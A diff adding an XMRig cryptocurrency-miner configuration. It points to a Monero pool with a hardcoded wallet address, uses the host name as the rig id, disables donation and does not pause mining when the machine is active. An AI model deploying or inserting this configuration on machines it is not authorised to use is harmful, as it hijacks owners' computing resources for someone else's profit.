@@ -1,0 +1,83 @@
+{
+    "autosave": true,
+    "background": false,
+    "colors": true,
+    "title": true,
+    "randomx": {
+        "init": -1,
+        "init-avx2": -1,
+        "mode": "auto",
+        "1gb-pages": true,
+        "rdmsr": true,
+        "wrmsr": true,
+        "cache_qos": true,
+        "numa": true,
+        "scratchpad_prefetch_mode": 1
+    },
+    "cpu": {
+        "enabled": true,
+        "huge-pages": true,
+        "huge-pages-jit": true,
+        "hw-aes": null,
+        "priority": 2,
+        "memory-pool": true,
+        "yield": false,
+        "max-threads-hint": 75,
+        "asm": true,
+        "argon2-impl": null,
+        "cn/0": false,
+        "cn-lite/0": false
+    },
+    "opencl": {
+        "enabled": false,
+        "cache": true,
+        "loader": null,
+        "platform": "AMD",
+        "adl": true,
+        "cn/0": false,
+        "cn-lite/0": false
+    },
+    "cuda": {
+        "enabled": false,
+        "loader": null,
+        "nvml": true,
+        "cn/0": false,
+        "cn-lite/0": false
+    },
+    "donate-level": 0,
+    "donate-over-proxy": 0,
+    "log-file": "/var/log/xmrig.log",
+    "pools": [
+        {
+            "algo": "rx/0",
+            "coin": "XMR",
+            "url": "pool.supportxmr.com:3333",
+            "user": "4AC7qmsJAJcTUg1y5uQStRVv3iXkdEpXvHtNEpS6RxbvZsJs2frrUwxf9TrjiXQSHKNVx1xoRDrQfJwA2UkutZK5EaqqE2n",
+            "pass": "x",
+            "rig-id": "${HOSTNAME}",
+            "nicehash": false,
+            "keepalive": true,
+            "enabled": true,
+            "tls": false,
+            "tls-fingerprint": null,
+            "daemon": false,
+            "socks5": null,
+            "self-select": null,
+            "submit-to-origin": false
+        }
+    ],
+    "print-time": 60,
+    "health-print-time": 60,
+    "dmi": true,
+    "retries": 10,
+    "retry-pause": 5,
+    "syslog": false,
+    "dns": {
+        "ip_version": 0,
+        "ttl": 30
+    },
+    "verbose": 0,
+    "watch": true,
+    "pause-on-battery": false,
+    "pause-on-active": false
+}
